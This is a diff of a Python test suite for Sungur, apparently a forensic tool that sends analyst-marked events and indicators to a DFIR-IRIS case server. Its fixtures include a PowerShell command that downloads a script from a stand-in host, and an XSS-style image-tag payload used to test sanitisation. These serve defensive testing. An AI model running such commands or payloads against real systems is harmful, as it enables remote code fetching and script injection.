@@ -15,7 +15,7 @@ os.environ.setdefault("SUNGUR_ADMIN_PASSWORD", "test-only-not-default")
 import duckdb  # noqa: E402
 from fastapi import HTTPException  # noqa: E402
 
-from app import auth, hxstore, iris, irisapi, irisclient, main, store  # noqa: E402
+from app import auth, hxstore, iris, irisapi, irisclient, main, store, ti  # noqa: E402
 from app.irisclient import IrisError  # noqa: E402
 
 KEY = "k" * 40
@@ -29,7 +29,7 @@ def req(user="ayse"):
 class FakeIris:
     """The parts of IRIS that Sungur uses, with the behaviour seen on a real 2.4.29."""
     def __init__(self):
-        self.version, self.db, self.calls, self.fail = "2.4.29", {}, [], {}
+        self.version, self.db, self.calls, self.fail, self.all_iocs = "2.4.29", {}, [], {}, {}
 
     def _hit(self, name):
         self.calls.append(name)
@@ -53,7 +53,7 @@ class FakeIris:
     def new(self, name="x", description="", visible=True, writable=True):
         cid = len(self.db) + 2
         self.db[cid] = {"id": cid, "name": f"#{cid} - {name}", "customer": "Nordlicht Test GmbH", "state": "Open", "closed": False,
-                        "writable": writable, "description": description, "visible": visible, "assets": [], "ev": [], "folders": [], "notes": {}}
+                        "writable": writable, "description": description, "visible": visible, "iocs": set(), "events": {}, "assets": [], "ev": [], "folders": [], "notes": {}}
         return cid
 
     def add_case(self, name, description, soc_id, customer, template=None):
@@ -75,6 +75,31 @@ class FakeIris:
         self._hit("add_evidence")
         self.db[cid]["ev"].append({**body, "id": len(self.db[cid]["ev"]) + 1})
         return len(self.db[cid]["ev"])
+
+    def ioc_types(self): return {"md5": 90, "sha1": 111, "sha256": 113, "ip-any": 76, "ip-dst": 77, "ip-src": 79, "domain": 20}
+    def tlps(self): return {"red": 1, "amber": 2, "green": 3, "clear": 4, "amber+strict": 5}
+    def categories(self): return {"Unspecified": 1, "Execution": 5, "Persistence": 6, "Command and Control": 13}
+    def iocs(self, cid): return [{**i, "ioc_type": "x"} for i in self.all_iocs.values() if i["ioc_id"] in self.db[cid]["iocs"]]
+
+    def add_ioc(self, cid, body):
+        self._hit("add_ioc")
+        i = self.all_iocs.setdefault((body["ioc_value"], body["ioc_type_id"]), {**body, "ioc_id": len(self.all_iocs) + 1})
+        self.db[cid]["iocs"].add(i["ioc_id"])
+        return i
+
+    def events(self, cid): return [{"event_id": k, "event_content": e["event_content"]} for k, e in self.db[cid]["events"].items()]
+    def event(self, cid, eid): return dict(self.db[cid]["events"][eid])
+
+    def add_event(self, cid, body):
+        assert re.fullmatch(r"\d{4}-\d\d-\d\dT\d\d:\d\d:\d\d\.\d{6}", body["event_date"])
+        eid = len(self.db[cid]["events"]) + 1
+        self.db[cid]["events"][eid] = body
+        self._hit("add_event")  # an error here comes after IRIS saved the event
+        return eid
+
+    def update_event(self, cid, eid, body):
+        self._hit("update_event")
+        self.db[cid]["events"][eid] = body
 
     def folders(self, cid):
         c = self.db[cid]
@@ -100,12 +125,12 @@ class FakeIris:
 
 class Base(unittest.TestCase):
     def setUp(self):
-        store.init(), hxstore.init(), iris.init()
+        store.init(), hxstore.init(), iris.init(), ti.init()
         with store.db() as c:
-            for t in ("cases", "investigations", "audit", "iris_settings", "iris_links", "iris_items", "iris_jobs"):
+            for t in ("cases", "investigations", "audit", "iris_settings", "iris_links", "iris_items", "iris_jobs", "iris_declined", "ti_cache"):
                 c.execute(f"DELETE FROM {t}")
         iris.save_settings(url="https://iris.example.com", pin=PIN, key=KEY)
-        self.iris = FakeIris()
+        self.iris, self.filled = FakeIris(), set()
         for p in (mock.patch.object(iris, "client", lambda: self.iris),
                   mock.patch.object(auth, "has_role", lambda u, r: {"viewer": 0, "analyst": 1, "admin": 2}[r] <= {"ayse": 1, "root": 2}.get(u, 0))):
             p.start()
@@ -133,6 +158,29 @@ class Base(unittest.TestCase):
                                                      "db": main.db_stamp(cid)} for i, (m, v) in enumerate(marks)}, "promoted": []})
         return cid
 
+    def mark(self, cid, *rows, ts="2026-12-10 10:00:00.250000"):
+        """Marked rows with their evidence: (verdict, title, mitre, row)."""
+        if cid not in self.filled:  # the rows stay the same when a mark changes
+            self.filled.add(cid)
+            self.fill(cid, rows)
+        main.save_analyst(cid, {"marks": {f"n:{i}": {
+            "node": "n", "row_id": i, "label": "Commands", "level": "high", "tags": ["c2"], "note": "", "ts": ts, "summary": row[:500],
+            "title": title, "verdict": v, "hash": f"h{title}", "db": main.db_stamp(cid)} for i, (v, title, _, row) in enumerate(rows)}, "promoted": []})
+
+    def fill(self, cid, rows):
+        con = duckdb.connect(str(store.case_dir(cid) / "case.duckdb"))
+        con.execute('CREATE TABLE IF NOT EXISTS nodes(id VARCHAR, "table" VARCHAR)')
+        con.execute("DELETE FROM nodes")
+        con.execute("INSERT INTO nodes VALUES('n', 'rows')")
+        con.execute("CREATE OR REPLACE TABLE rows(row_id BIGINT, cmd VARCHAR, extra VARCHAR)")
+        con.execute("CREATE OR REPLACE TABLE findings(node VARCHAR, row_id BIGINT, mitre VARCHAR, level VARCHAR, suppressed BOOLEAN)")
+        for i, (_, _, mitre, row) in enumerate(rows):
+            con.execute("INSERT INTO rows VALUES(?, ?, ?)", (i, row, None))
+            con.execute("INSERT INTO findings VALUES('n', ?, ?, 'high', FALSE)", (i, mitre))
+        con.close()
+
+    def events(self, iid=None): return [i for i in iris.build(iid or self.iid)[1] if i["kind"] == "event"]
+
     def preview(self, iid=None): return irisapi.preview(iid or self.iid, req())
 
     def send(self, iid=None, picks=None, **target):
@@ -150,16 +198,15 @@ class Building(Base):
     def test_items(self):
         self.case("PC-1", "b" * 64, "pc-1", "b.zip", marks=[("evil.exe", "confirmed"), ("fine.exe", "benign")])
         _, items, pending = iris.build(self.iid)
-        self.assertEqual([i["kind"] for i in items], ["asset", "evidence", "evidence", "note", "note"])  # one host, two files
+        self.assertEqual([i["kind"] for i in items], ["asset", "evidence", "evidence", "event", "note", "note"])  # one host, two files
         self.assertEqual(pending, [])
         asset = items[0]["body"]
         self.assertEqual((asset["asset_name"], asset["asset_ip"], asset["asset_domain"], asset["type"]),
                          ("PC-1", "192.0.2.7", "corp.example", "Windows - Server"))
         self.assertEqual((items[1]["body"]["acquisition_date"], items[1]["body"]["file_hash"]), ("2026-12-10T11:57:02", "a" * 64))
-        note = items[3]["body"]["content"]
-        self.assertIn("evil.exe", note)
-        self.assertNotIn("fine.exe", note)  # only suspicious and confirmed go
-        self.assertIn("3 high, 1 low", note)
+        self.assertEqual(items[3]["title"], "evil.exe")  # only suspicious and confirmed go
+        self.assertNotIn("fine.exe", json.dumps(items))
+        self.assertIn("3 high, 1 low", items[4]["body"]["content"])
 
     def test_hunt_zip_is_one_evidence_entry(self):
         self.case("PC-2", "a" * 64, "pc-2")
@@ -196,18 +243,175 @@ class Building(Base):
         self.assertIsNone(iris.utc(None))
 
 
+class Events(Base):
+    EVIL = "powershell iwr http://evil.example.com:8080/a.ps1 -o x; ping 8.8.4.4; ping 10.1.2.3; SHA256=" + "C" * 64 + ",IMPHASH=" + "d" * 32
+
+    def test_event(self):
+        self.mark(self.a, ("confirmed", "Download", "T1059.001", self.EVIL))
+        e = self.events()[0]
+        b = e["body"]
+        self.assertEqual((e["title"], b["date"], b["category"], b["host"]), ("Download", "2026-12-10T10:00:00.250000", "Execution", "PC-1"))
+        self.assertEqual(b["iocs"], ["8.8.4.4", "c" * 64, "evil.example.com"])
+        self.assertIn("cmd: " + self.EVIL, b["raw"])
+        self.assertEqual(b["tags"], "sungur,confirmed,c2")
+        self.assertNotIn("evil", next(i for i in iris.build(self.iid)[1] if i["key"] == "note:pc-1")["body"]["content"])  # not twice
+
+    def test_without_a_time_it_stays_in_the_note(self):
+        self.mark(self.a, ("suspicious", "history line", "", self.EVIL), ts=None)
+        items = iris.build(self.iid)[1]
+        self.assertFalse([i for i in items if i["kind"] == "event"])
+        self.assertIn("history line", next(i for i in items if i["key"] == "note:pc-1")["body"]["content"])
+        self.assertIn("ioc:evil.example.com", [i["key"] for i in items])
+
+    def test_time_from_the_row(self):
+        t = "2026-12-10 10:00:00"
+        self.assertEqual(iris._own_time("conn_events", {"Event Time": t}), t)
+        self.assertEqual(iris._own_time("evtx_security", {"Creation Time": t}), t)
+        self.assertIsNone(iris._own_time("files", {"Creation Time": t, "Mtime": t, "created": t}))
+
+    def test_event_log_row_without_a_finding(self):
+        m = {"id": "x", "title": "evtx_security row 7", "node": "evtx_security", "row_id": 7, "node_label": "Security", "summary": "", "note": "",
+             "verdict": "confirmed", "level": "high", "tags": [], "files": ["a.zip"], "ts": "2026-12-10 10:00:00", "mitre": "",
+             "row": {"event_identifier": "4720", "source_name": "Security-Auditing"}}
+        self.assertEqual(iris._event("h", "PC-1", m, [])["title"], "Event 4720, Security-Auditing")
+
+    def test_same_row_in_two_collections_is_one_event(self):
+        b = self.case("PC-1", "b" * 64, "pc-1", "b.zip")
+        self.mark(self.a, ("suspicious", "Download", "", "x y"))
+        self.mark(b, ("confirmed", "Download", "", "x y"))
+        e, = self.events()
+        self.assertEqual(e["body"]["tags"], "sungur,confirmed,c2")
+        self.assertIn("a.zip, b.zip", e["body"]["source"])
+
+    def test_indicators(self):
+        get = iris.indicators
+        self.assertEqual(get({"a": '["x", {"b": "\\n8.8.4.4:443"}]'}), {"8.8.4.4": "ip"})  # inside stored JSON
+        self.assertEqual(get({"QueryName": "evil.example.com."}), {"evil.example.com": "domain"})
+        self.assertEqual(get({"hostname": "evil.example.com"}, "hx_dnslookup"), {"evil.example.com": "domain"})
+        self.assertEqual(get({"imphash": "a" * 32, "md5": "B" * 32, "sha1": "da39a3ee5e6b4b0d3255bfef95601890afd80709"}), {"b" * 32: "hash"})
+        for row in ({"hostname": "pc-1.example.com"}, {"url": "http://srv.corp.example/x"}, {"url": "http://printer.local/"}, {"url": "http://intranet/"},
+                    {"ip": "10.1.2.3"}, {"ip": "fe80::1"}, {"file_version": "26.3.0.1"}, {"t": "Version=26.3.0.1"}, {"t": "1.2.3.4.5"}, {"t": "a.exe"}):
+            self.assertEqual(get(row, "n", "corp.example"), {}, row)
+
+    def test_ioc_text_names_no_customer(self):
+        ti.cache_put("8.8.4.4", "abuseipdb", "ip", "ok", {"source": "abuseipdb", "found": True, "abuse_confidence_score": 0, "total_reports": 0})
+        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
+        iocs = {i["title"]: i for i in iris.build(self.iid)[1] if i["kind"] == "ioc"}
+        text = json.dumps(list(iocs.values()))
+        for private in ("PC-1", "corp.example", "Case one", "a.zip"):
+            self.assertNotIn(private, text)
+        self.assertEqual((iocs["8.8.4.4"]["body"]["ioc_description"], iocs["8.8.4.4"]["tick"]), ("AbuseIPDB score 0. Added from Sungur.", False))
+        self.assertTrue(iocs["c" * 64]["tick"])
+
+    def test_no_working_tags_or_empty_lines(self):
+        bad = "<img src=x onerror=alert(1)>\n\n\n![x](http://evil.example/a.png)\r\n\r\n</code><!-- ```"
+        self.mark(self.a, ("confirmed", bad, "", bad))
+        e, = self.events()
+        self.assertNotRegex(e["title"] + e["body"]["content"] + e["body"]["source"], r"<[a-zA-Z/!?]")
+        self.assertNotIn("\n\n", e["body"]["content"])  # IRIS cuts there
+        self.assertIn("<img", e["body"]["raw"])  # shown in a form field only
+        self.assertNotRegex(iris.flat("a\n<IMG x> </b> <!-- <?"), r"<[a-zA-Z/!?]|\n")
+
+    def sent(self):
+        self.mark(self.a, ("confirmed", "Download", "T1059", self.EVIL))
+        self.send(new=self.NEW)
+        cid = iris.link(self.iid)["iris_case"]
+        return cid, self.iris.db[cid]
+
+    def test_links_and_order(self):
+        self.mark(self.a, ("confirmed", "Download", "T1059", self.EVIL))
+        picks = [irisapi.Pick(key=i["key"], hash=i["hash"], tlp="red" if i["title"] == "8.8.4.4" else "", type="ip-dst" if i["title"] == "8.8.4.4" else "")
+                 for i in reversed(self.preview()["items"])]  # the order of the page does not matter
+        job, states = self.send(picks=picks, new=self.NEW)
+        self.assertEqual((job["state"], set(states.values())), ("done", {"created"}))
+        c = self.iris.db[iris.link(self.iid)["iris_case"]]
+        self.assertEqual((c["events"][1]["event_assets"], sorted(c["events"][1]["event_iocs"])), ([1], [1, 2, 3]))
+        self.assertIn(("8.8.4.4", 77), self.iris.all_iocs)
+        self.assertEqual(self.iris.all_iocs["8.8.4.4", 77]["ioc_tlp_id"], 1)
+        self.assertEqual({i["state"] for i in self.preview()["items"]}, {"sent"})
+
+    def test_nothing_twice(self):
+        cid, c = self.sent()
+        before = repr(self.iris.db)
+        with store.db() as d:
+            d.execute("DELETE FROM iris_items")
+        _, states = self.send()
+        self.assertEqual((set(states.values()), repr(self.iris.db)), ({"exists"}, before))
+
+    def test_event_saved_but_answered_with_an_error(self):
+        self.iris.fail["add_event"] = IrisError(400, "Error while saving linked assets")
+        cid, c = self.sent()
+        c["events"][1]["event_assets"] = []
+        self.iris.fail.clear()
+        self.assertEqual(self.send()[1], {"Download": "exists"})
+        self.assertEqual((len(c["events"]), c["events"][1]["event_assets"]), (1, [1]))  # completed, not doubled
+
+    def test_update_until_edited(self):
+        cid, c = self.sent()
+        c["events"][1]["event_category_id"] = 6  # what an edit in IRIS looks like
+        self.mark(self.a, ("suspicious", "Download", "T1059", self.EVIL))
+        self.assertEqual(self.send()[1], {"Download": "skipped"})
+        self.assertEqual(c["events"][1]["event_category_id"], 6)
+        c["events"].clear()
+        self.assertEqual(self.send()[1], {"Download": "skipped"})  # deleted in IRIS: not brought back
+        self.assertEqual(c["events"], {})
+
+    def test_update_keeps_a_chosen_category(self):
+        self.mark(self.a, ("confirmed", "Download", "T1059", self.EVIL))
+        self.send(picks=[irisapi.Pick(key=i["key"], hash=i["hash"], category="Command and Control" if i["kind"] == "event" else "")
+                         for i in self.preview()["items"]], new=self.NEW)
+        c = self.iris.db[iris.link(self.iid)["iris_case"]]
+        self.assertEqual(c["events"][1]["event_category_id"], 13)
+        self.mark(self.a, ("suspicious", "Download", "T1059", self.EVIL))
+        self.assertEqual(self.send()[1], {"Download": "updated"})
+        self.assertEqual((c["events"][1]["event_category_id"], c["events"][1]["event_tags"]), (13, "sungur,suspicious,c2"))
+
+    def test_no_longer_marked(self):
+        cid, c = self.sent()
+        self.assertEqual(self.preview()["unmarked"], [])
+        self.mark(self.a, ("benign", "Download", "T1059", self.EVIL))
+        self.assertEqual((self.preview()["unmarked"], len(c["events"])), ([1], 1))
+
+    def test_ioc_known_from_another_customer_is_not_changed(self):
+        self.iris.all_iocs["evil.example.com", 20] = {"ioc_id": 9, "ioc_value": "evil.example.com", "ioc_type_id": 20, "ioc_tlp_id": 1, "ioc_description": "theirs"}
+        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
+        job, _ = self.send(new=self.NEW)
+        r, = [r for r in job["results"] if r["title"] == "evil.example.com"]
+        self.assertIn("its text and TLP stay", r["message"])
+        self.assertEqual(self.iris.all_iocs["evil.example.com", 20]["ioc_description"], "theirs")
+        self.assertFalse(hasattr(irisclient.Client, "update_ioc"))
+
+    def test_unticked_stays_unticked(self):
+        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
+        self.send(picks=[irisapi.Pick(key=i["key"], hash=i["hash"]) for i in self.preview()["items"] if i["title"] != "evil.example.com"], new=self.NEW)
+        left = {i["title"]: i.get("tick") for i in self.preview()["items"] if i["state"] == "new"}
+        self.assertEqual(left, {"evil.example.com": False})
+        self.send()  # ticked by hand
+        self.assertEqual(iris.declined(self.iid), set())
+
+    def test_unticked_host_and_bad_choices(self):
+        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
+        items = self.preview()["items"]
+        by = {i["kind"]: i for i in items}
+        for bad in ({"tlp": "white"}, {"type": "sha1"}):
+            with self.assertRaises(HTTPException):
+                irisapi.send(self.iid, irisapi.SendReq(items=[irisapi.Pick(key=by["ioc"]["key"], hash=by["ioc"]["hash"], **bad)], new=self.NEW), req())
+        job, _ = self.send(picks=[irisapi.Pick(key=by["event"]["key"], hash=by["event"]["hash"])], new=self.NEW)
+        self.assertIn("not linked", job["results"][0]["message"])
+
+
 class Sending(Base):
     def test_new_case_then_nothing_twice(self):
         job, states = self.send(new=self.NEW)
         self.assertEqual((job["state"], set(states.values())), ("done", {"created"}))
         self.assertEqual(self.iris.asked, ("Case one", "INC-1", 2, 1))
         self.assertEqual({i["state"] for i in self.preview()["items"]}, {"sent"})
-        before = json.dumps(self.iris.db)
+        before = repr(self.iris.db)
         with store.db() as c:
             c.execute("DELETE FROM iris_items")  # as if the job had been cut off
         _, states = self.send()
         self.assertEqual(set(states.values()), {"exists"})
-        self.assertEqual(json.dumps(self.iris.db), before)
+        self.assertEqual(repr(self.iris.db), before)
 
     def test_answer_to_the_new_case_got_lost(self):
         def lost(*a):
